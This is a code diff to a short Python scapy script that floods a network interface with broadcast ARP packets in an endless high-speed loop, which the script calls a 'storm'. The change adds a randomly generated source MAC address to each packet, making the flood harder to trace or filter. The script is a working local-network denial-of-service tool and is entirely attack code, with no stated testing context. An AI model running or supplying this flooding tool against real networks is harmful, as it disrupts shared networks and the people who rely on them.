@@ -7,10 +7,18 @@ if len(sys.argv) != 2:
     sys.exit(1)
 
 from scapy.all import sendp, Ether, ARP, conf, sendpfast
+import utils.utils as utils
 
 conf.verb = 0
+
+####
+#EDIT ME!!!
+####
+
+srcMac = utils.genRandMac()
+
 print("Starting storm")
 
-arp = (Ether(dst="ff:ff:ff:ff:ff:ff") / ARP())
+arp = (Ether(src=srcMac, dst="ff:ff:ff:ff:ff:ff") / ARP())
 
 sendpfast(arp, loop=1, iface=sys.argv[1])
